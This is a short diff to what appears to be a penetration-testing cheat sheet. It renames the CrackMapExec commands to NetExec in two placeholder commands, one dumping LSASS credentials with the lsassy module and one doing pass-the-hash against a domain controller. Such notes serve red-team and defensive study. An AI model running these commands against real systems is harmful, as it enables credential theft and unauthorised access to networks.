@@ -118,10 +118,10 @@ Based on findings:
 ### From Local Admin
 ```bash
 # Dump LSASS
-cme smb <target> -u <user> -p <pass> -M lsassy
+nxc smb <target> -u <user> -p <pass> -M lsassy
 
 # Pass-the-Hash
-cme smb <dc-ip> -u <user> -H <ntlm-hash>
+nxc smb <dc-ip> -u <user> -H <ntlm-hash>
 ```
 
 ### From ADCS Cert
